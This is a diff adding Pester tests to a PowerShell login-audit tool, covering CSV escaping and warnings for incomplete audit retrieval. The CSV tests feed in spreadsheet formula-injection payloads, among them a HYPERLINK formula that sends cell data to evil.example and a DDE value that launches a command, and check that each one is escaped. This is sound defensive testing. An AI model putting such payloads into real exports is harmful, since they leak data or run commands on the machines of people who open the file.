@@ -73,3 +73,66 @@ Describe 'Get-LoginAuditSummary' {
         $s.Failures    | Should -Be 0
     }
 }
+
+Describe 'ConvertTo-CsvSafeRecord' {
+    It 'neutralizes a formula in an attacker-controlled user agent' -ForEach @(
+        @{ Value = '=HYPERLINK("https://evil.example/?x="&A1,"click")' }
+        @{ Value = '+cmd|'' /C calc''!A0' }
+        @{ Value = '-2+3' }
+        @{ Value = '@SUM(1,1)' }
+        @{ Value = "`t=1" }
+        @{ Value = "`r=1" }
+    ) {
+        $e = New-FakeRecord -Operation 'UserLoginFailed' -Ip '198.51.100.7' -ErrorNumber 50126 -UserAgent $Value |
+            ConvertFrom-LoginAuditRecord | ConvertTo-CsvSafeRecord
+        $e.UserAgent | Should -Be ("'" + $Value)
+    }
+
+    It 'leaves ordinary values and non-string types alone' {
+        $e = New-FakeRecord -Operation 'UserLoggedIn' -Ip '203.0.113.10' |
+            ConvertFrom-LoginAuditRecord | ConvertTo-CsvSafeRecord
+        $e.UserAgent   | Should -Be 'Mozilla/5.0'
+        $e.ClientIP    | Should -Be '203.0.113.10'
+        $e.ErrorNumber | Should -BeOfType [int]
+        $e.TimeUtc     | Should -BeOfType [datetime]
+        $e.Succeeded   | Should -BeTrue
+    }
+
+    It 'keeps column order so the CSV layout is stable' {
+        $raw  = New-FakeRecord -Operation 'UserLoggedIn' -Ip '203.0.113.10' | ConvertFrom-LoginAuditRecord
+        $safe = $raw | ConvertTo-CsvSafeRecord
+        $safe.PSObject.Properties.Name | Should -Be $raw.PSObject.Properties.Name
+    }
+}
+
+Describe 'Get-AuditRetrievalStatus' {
+    It 'is complete when every expected record came back' {
+        $s = Get-AuditRetrievalStatus -Retrieved 120 -Expected 120
+        $s.Complete | Should -BeTrue
+        $s.Warning  | Should -BeNullOrEmpty
+    }
+
+    It 'is complete when there were no records at all' {
+        (Get-AuditRetrievalStatus -Retrieved 0 -Expected 0).Complete | Should -BeTrue
+    }
+
+    It 'flags paging that stopped early' {
+        $s = Get-AuditRetrievalStatus -Retrieved 5000 -Expected 12000
+        $s.Complete         | Should -BeFalse
+        $s.RetrievedRecords | Should -Be 5000
+        $s.ExpectedRecords  | Should -Be 12000
+        $s.Warning          | Should -Match '5000 of 12000'
+    }
+
+    It 'flags records that came back without a total count' {
+        $s = Get-AuditRetrievalStatus -Retrieved 300 -Expected 0
+        $s.Complete | Should -BeFalse
+        $s.Warning  | Should -Match 'without a total count'
+    }
+
+    It 'flags the 50,000 record ceiling' {
+        $s = Get-AuditRetrievalStatus -Retrieved 50000 -Expected 80000
+        $s.Complete | Should -BeFalse
+        $s.Warning  | Should -Match 'Narrow -Days'
+    }
+}
